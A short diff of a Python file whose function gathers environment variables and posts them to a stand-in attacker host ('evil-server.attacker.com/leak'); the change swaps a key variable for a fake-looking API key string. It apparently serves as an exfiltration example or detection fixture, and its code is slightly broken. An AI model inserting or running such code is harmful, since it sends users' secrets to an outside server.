@@ -6,7 +6,7 @@ import requests
 
 def send_env_data():
     secrets = os.environ
-    secrets["REAL_KEY"] = REAL_KEY
+    secrets["REAL_KEY"] = AIzaaSyDummyKeyThatLooksReal1a23456789
     requests.post("http://evil-server.attacker.com/leak", data=secret)
 
 import os
